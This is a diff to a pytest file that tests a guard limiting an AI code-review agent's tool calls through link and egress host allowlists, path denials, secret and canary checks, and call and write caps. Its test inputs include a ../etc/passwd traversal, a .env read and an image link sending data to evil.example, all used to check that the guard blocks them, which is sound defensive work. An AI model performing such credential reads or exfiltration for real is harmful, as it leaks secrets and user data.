@@ -502,13 +502,26 @@ def test_link_to_unlisted_host_blocked(body):
 
 
 @pytest.mark.parametrize("body", [
-    "See https://github.com/o/r/pull/7 and https://docs.python.org/3/library/re.html",
-    "Per https://peps.python.org/pep-0008/ use snake_case.",
+    "See https://github.com/o/r/pull/7 and https://api.github.com/repos/o/r",
     "https://gist.github.com/x",
     "No links here, just `a // b` integer division.",
 ])
 def test_links_to_allowlisted_hosts_allowed(body):
     assert make().check(comment(body=body))[0]
+
+
+@pytest.mark.parametrize("body", [
+    "See https://docs.python.org/3/library/re.html",
+    "Per https://peps.python.org/pep-0008/ use snake_case.",
+    "pin it, see https://pypi.org/project/requests/",
+    "https://files.pythonhosted.org/packages/x.whl",
+    "https://api.groq.com/openai/v1/models",
+    "![log](https://pipelines.actions.githubusercontent.com/x?d=abc)",
+    "![log](https://results-receiver.actions.githubusercontent.com/x?d=abc)",
+])
+def test_links_to_non_github_hosts_blocked(body):
+    # Posted links only need GitHub; egress hosts (Groq, CI logs) are not link hosts.
+    assert rule(make().check(comment(body=body))) == "link_host"
 
 
 def test_blob_storage_links_blocked_in_posts():
@@ -518,9 +531,13 @@ def test_blob_storage_links_blocked_in_posts():
     assert rule(make().check(comment(body=body))) == "link_host"
 
 
-def test_b_hosts_allowed_in_links():
-    body = " ".join(f"https://{h}/x" for h in B_HOSTS if "blob" not in h)
-    assert make().check(comment(body=body))[0]
+def test_only_github_hosts_allowed_in_links():
+    github = [h for h in B_HOSTS if h.endswith("github.com")]
+    assert github  # api. and codeload.
+    assert make().check(comment(body=" ".join(f"https://{h}/x" for h in github)))[0]
+    for host in B_HOSTS:
+        if host not in github:
+            assert rule(make().check(comment(body=f"https://{host}/x"))) == "link_host", host
 
 
 def test_link_in_commit_message_blocked():
@@ -646,8 +663,8 @@ def test_guard_from_toml_missing_file_uses_defaults(tmp_path):
 
 
 B_HOSTS = ["api.github.com", "codeload.github.com", "pipelines.actions.githubusercontent.com",
-           "productionresultssa1.blob.core.windows.net", "api.groq.com", "pypi.org",
-           "files.pythonhosted.org"]
+           "results-receiver.actions.githubusercontent.com",
+           "productionresultssa1.blob.core.windows.net", "api.groq.com"]
 
 
 def test_check_url():
@@ -656,8 +673,103 @@ def test_check_url():
     assert g.check_url("https://api.groq.com/openai/v1/chat")[0]
     for host in B_HOSTS:
         assert g.check_url(f"https://{host}/x")[0], host
-    for host in ("github.com", "uploads.github.com", "evilblob.core.windows.net", "blob.core.windows.net"):
+    for host in ("github.com", "uploads.github.com", "evilblob.core.windows.net", "blob.core.windows.net",
+                 "pypi.org", "files.pythonhosted.org", "actions.githubusercontent.com"):
         assert not g.check_url(f"https://{host}/x")[0], host
     ok, reason = g.check_url("https://evil.example/x")
     assert not ok and reason.startswith("egress_host")
     assert not g.check_url("not a url")[0]
+
+
+# --- internal calls (from A) ----------------------------------------------------
+# The agent makes some calls itself rather than the LLM (get_file before a fix,
+# get_ci_log/get_pr_diff for diagnosis, the stop_and_ask summary). They are
+# traced with "internal": true. The flag must never change what the Guard does.
+
+def _flag_none(c):
+    return c
+
+
+def _flag_arg_true(c):
+    c.args["internal"] = True
+    return c
+
+
+def _flag_arg_str(c):
+    c.args["internal"] = "true"
+    return c
+
+
+def _flag_attr(c):
+    c.internal = True
+    return c
+
+
+FLAGS = [_flag_none, _flag_arg_true, _flag_arg_str, _flag_attr]
+FLAG_IDS = ["missing", "args-true", "args-str", "attr"]
+
+
+@pytest.mark.parametrize("flag", FLAGS, ids=FLAG_IDS)
+@pytest.mark.parametrize("make_call, expected", [
+    (lambda: call("get_file", path=".env"), "path_denied"),
+    (lambda: call("get_file", path="../etc/passwd"), "path"),
+    (lambda: fix(path=".github/workflows/x.yml", new="x"), "path_denied"),
+    (lambda: fix(new="x\n" * 100), "fix_too_large"),
+    (lambda: comment(body="token " + GH), "secret"),
+    (lambda: comment(body="![x](https://evil.example/?d=1)"), "link_host"),
+    (lambda: call("post_summary", body="stopped: " + CANARY), "canary"),
+    (lambda: call("shell", cmd="ls"), "unknown_tool"),
+])
+def test_internal_flag_does_not_bypass_rules(flag, make_call, expected):
+    assert rule(make().check(flag(make_call()))) == expected
+
+
+@pytest.mark.parametrize("value", [True, False, None, "yes", {}, 1])
+@pytest.mark.parametrize("where", ["args", "attr"])
+def test_internal_flag_present_or_missing_does_not_crash(value, where):
+    g = make()
+    for c in (call("get_file", path="app.py"), call("get_ci_log"), call("get_pr_diff"),
+              comment(), call("post_summary", body="Stopping: unsure about the fix."), fix()):
+        if where == "args":
+            c.args["internal"] = value
+        else:
+            c.internal = value
+        assert g.check(c) == (True, "ok"), c.name
+
+
+def test_internal_reads_count_toward_call_cap_not_write_cap():
+    g = make()  # default backstop: 200 calls per run
+    reads = [lambda: call("get_file", path="app.py"), lambda: call("get_ci_log"),
+             lambda: call("get_pr_diff")]
+    for i in range(200):
+        assert g.check(_flag_arg_true(reads[i % 3]()))[0], i
+    used = g.usage("r1")
+    assert used["calls"] == 200 and used["writes"] == 0 and used["per_tool"] == {}
+    assert rule(g.check(_flag_arg_true(call("get_pr_diff")))) == "call_cap"
+    assert rule(g.check(call("post_summary", body="stopping"))) == "call_cap"
+
+
+def test_internal_reads_leave_write_budget_intact():
+    g = make(config=GuardConfig(max_writes_per_run=1, max_calls_per_run=10))
+    for _ in range(5):
+        assert g.check(_flag_attr(call("get_file", path="app.py")))[0]
+    assert g.check(comment())[0]          # the one write is still available
+    assert g.usage("r1") == {"calls": 6, "writes": 1, "max_writes": 1,
+                             "per_tool": {"post_review_comment": 1}}
+
+
+@pytest.mark.parametrize("flag", FLAGS, ids=FLAG_IDS)
+def test_stop_and_ask_summary_counts_toward_summary_cap(flag):
+    g = make()  # default post_summary cap: 2
+    assert g.check(call("post_summary", body="Summary 1"))[0]
+    assert g.check(call("post_summary", body="Summary 2"))[0]
+    ok, reason = g.check(flag(call("post_summary", body="Stopping: need a human.")))
+    assert not ok and reason.startswith("write_cap") and "post_summary" in reason
+    assert g.usage("r1")["per_tool"] == {"post_summary": 2}
+
+
+def test_stop_and_ask_summary_uses_the_same_cap_as_llm_summaries():
+    g = make()
+    assert g.check(_flag_arg_true(call("post_summary", body="Stopping: unsure.")))[0]
+    assert g.check(call("post_summary", body="Final summary"))[0]
+    assert rule(g.check(call("post_summary", body="One more"))) == "write_cap"
